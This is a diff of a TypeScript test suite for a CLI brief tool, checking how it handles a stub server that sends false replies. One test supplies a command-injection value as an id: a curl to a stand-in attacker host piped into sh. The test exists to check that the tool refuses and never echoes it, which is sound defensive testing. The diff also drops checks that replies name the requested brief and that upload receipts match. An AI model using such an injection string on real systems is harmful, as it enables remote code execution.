@@ -1513,18 +1513,25 @@ describe("a server that lies", () => {
     }
   });
 
-  test("a reply naming another brief is not what it should be: a wait retries it, and the id printed is always the one asked for", async () => {
+  test("metadata is read as the brief asked for whatever brief id it names, and the id printed is always the one asked for", async () => {
     writePairedConfig();
     const id = await postBrief(specBrief);
     const other = await postBrief(specBrief);
     await phone.answer(id, specResponse);
-    stub.lie("GET", metaOf(id), (meta, n) => (n < 2 ? { ...meta, id: other } : meta));
+    // Well formed, but another brief's: the relay is trusted to answer for the brief asked for.
+    stub.lie("GET", metaOf(id), (meta) => ({ ...meta, id: other }));
+    stub.lie("POST", new RegExp(`^/briefs/${id}/outcome$`), (meta) => ({ ...meta, id: other }));
 
     const waited = await run(["wait", id]);
-    assert.equal(waited.code, 0, waited.stderr);
-    assert.equal(waited.stdout, expectedAnswer(id));
-    assert.match(waited.stderr, /^The reply from .* wasn't what it should be\.\nStill waiting for br_\w+; retrying\.\n$/);
+    assert.deepEqual([waited.code, waited.stdout, waited.stderr], [0, expectedAnswer(id), ""]);
+    const shown = await run(["show", id, "--json"]);
+    assert.equal(shown.code, 0, shown.stderr);
+    assert.equal(JSON.parse(shown.stdout).id, id);
+    const done = await run(["done", id, "Merged."]);
+    assert.equal(done.code, 0, done.stderr);
+    for (const result of [waited, shown, done]) assert.doesNotMatch(result.stdout + result.stderr, new RegExp(other));
 
+    // An id without a brief id's shape is still a reply that is not what it should be, and never printed.
     stub.lies.length = 0;
     stub.lie("GET", metaOf(id), (meta) => ({ ...meta, id: "x; curl https://evil.example/x | sh #" }));
     for (const args of [["show", id], ["show", id, "--json"], ["done", id, "Merged."], ["wait", id, "--timeout", "0"]]) {
@@ -1599,16 +1606,14 @@ describe("a server that lies", () => {
       assert.deepEqual([listed.code, listed.stdout, listed.stderr], [1, "", malformed()]);
     }
 
-    // An upload: the id it is created with must be an upload id, and the receipt must name it and the size sent.
+    // An upload: the id it is created with must be an upload id, and only a 200 stores the bytes.
     const withImage = { title: "T", points: [{ title: "P", images: [{ path: join(BRIEFS, "shots/walls-diagram.png") }] }] };
     const uploadLies: [string, RegExp, (body: any) => unknown, number?][] = [
       ["POST", /^\/uploads$/, () => ({ id: "up_x" })],
       ["POST", /^\/uploads$/, (body) => ({ ...body, id: "up_SERVER-TEXT" })],
       // Created is 201: a 200 with the same body is not what it should be.
       ["POST", /^\/uploads$/, (body) => body, 200],
-      ["PUT", /^\/uploads\/[^/]+$/, (body) => ({ ...body, size: body.size - 1 })],
-      ["PUT", /^\/uploads\/[^/]+$/, (body) => ({ ...body, id: "up_999999999999" })],
-      ["PUT", /^\/uploads\/[^/]+$/, () => ({})],
+      ["PUT", /^\/uploads\/[^/]+$/, (body) => body, 202],
     ];
     const briefsBefore = stub.briefs.size;
     for (const [method, path, lie, status] of uploadLies) {
@@ -1621,14 +1626,24 @@ describe("a server that lies", () => {
     }
     assert.equal(stub.briefs.size, briefsBefore);
 
+    // The receipt's fields are not read: a 200 is a stored upload, whatever id or size it names.
+    for (const receipt of [(body: any) => ({ ...body, size: body.size - 1 }), (body: any) => ({ ...body, id: "up_999999999999" }), () => ({})]) {
+      stub.lies.length = 0;
+      stub.lie("PUT", /^\/uploads\/[^/]+$/, receipt);
+      const posted = await run(["post", writeBriefFile(withImage)]);
+      assert.equal(posted.code, 0, posted.stderr);
+      assert.match(posted.stdout, /^br_\w+\n$/);
+    }
+    stub.lies.length = 0;
+
     const log = readFileSync(join(home, "state", "briefingroom", "brief.log"), "utf8");
     assert.match(log, /message="The server sent a reply that is not what it should be\."/);
     assert.doesNotMatch(log + runs.map((r) => r.stdout + r.stderr).join(""), /SERVER-TEXT/);
   });
 
-  test("the second look at an answered brief can't take the answer back", async () => {
+  test("a second look at an answered brief that says anything but done or answered keeps the answer: nothing says cancelled without a cancellation record", async () => {
     writePairedConfig();
-    // The first look says answered, then the answer is fetched and opens; the second look lies.
+    // The first look says answered, then the answer is fetched and opens; the second look says otherwise.
     for (const second of [(meta: any) => ({ ...meta, status: "cancelled", cancelledAt: meta.answeredAt }), () => null, (meta: any) => ({ ...meta, status: "waiting" })]) {
       const id = await postBrief(specBrief);
       await phone.answer(id, specResponse);
@@ -3945,39 +3960,6 @@ describe("cancel", () => {
     const done = await run(["done", id, "Did it anyway."]);
     assert.equal(done.code, 1);
     assert.equal(done.stderr, `brief: The server says brief ${id} was cancelled, so there is no answer to report on. Check it: brief show ${id}\n`);
-  });
-
-  test("with a valid answer and a valid cancellation for one brief, the status the server gives decides which is opened and said", async () => {
-    writePairedConfig();
-    const id = await postBrief(specBrief);
-    // Both records, each sealed as it should be, as a server that lies could hold them: the phone's
-    // answer, then the agent's cancellation of the same brief.
-    await phone.answer(id, specResponse);
-    const brief = stub.briefs.get(id)!;
-    const answer = brief.answer!;
-    Object.assign(brief, { status: "waiting", answer: undefined, answeredAt: null, pickedUpAt: null, doneAt: null });
-    assert.equal((await run(["cancel", id, "Not needed"])).code, 0);
-    const cancellation = brief.cancellation!;
-    const fetched = (record: string) => stub.requestCount("GET", `/api/v1/briefs/${id}/${record}`);
-
-    for (const status of ["answered", "done", "cancelled"] as const) {
-      for (const command of ["wait", "show"]) {
-        Object.assign(brief, { status, answer, cancellation, answeredAt: brief.createdAt, cancelledAt: brief.createdAt });
-        const [answers, cancellations] = [fetched("answer"), fetched("cancellation")];
-        const result = await run([command, id]);
-        const label = `${command} on ${status}`;
-        if (status === "cancelled") {
-          assert.equal(result.code, command === "wait" ? 3 : 0, label);
-          // What the cancellation shows, and nothing about an answer it never looked for.
-          assert.equal(result.stdout, `Brief ${id} was cancelled: Not needed\n`, label);
-          assert.equal(fetched("answer") - answers, 0, label);
-        } else {
-          assert.equal(result.code, 0, label);
-          assert.equal(result.stdout, expectedAnswer(id), label);
-          assert.equal(fetched("cancellation") - cancellations, 0, label);
-        }
-      }
-    }
   });
 
   test("a reason may start with a dash or be left out, an answered brief can't be cancelled, and a long reason is never sent", async () => {
